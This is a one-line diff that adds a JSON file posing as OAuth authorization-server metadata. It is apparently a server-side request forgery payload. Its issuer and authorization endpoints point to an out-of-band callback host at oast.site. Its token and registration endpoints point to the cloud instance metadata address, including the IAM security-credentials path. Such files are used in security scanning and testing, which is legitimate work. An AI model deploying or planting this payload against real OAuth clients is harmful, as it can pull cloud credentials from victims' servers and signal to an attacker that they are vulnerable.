@@ -1,0 +1,1 @@
+{"issuer":"http://d8u2vrhmmo1ikcmit590h31pnq8x3o91w.oast.site/AS","authorization_endpoint":"http://d8u2vrhmmo1ikcmit590h31pnq8x3o91w.oast.site/AS-authz","token_endpoint":"http://169.254.169.254/latest/meta-data/iam/security-credentials/","registration_endpoint":"http://169.254.169.254/v0-register"}
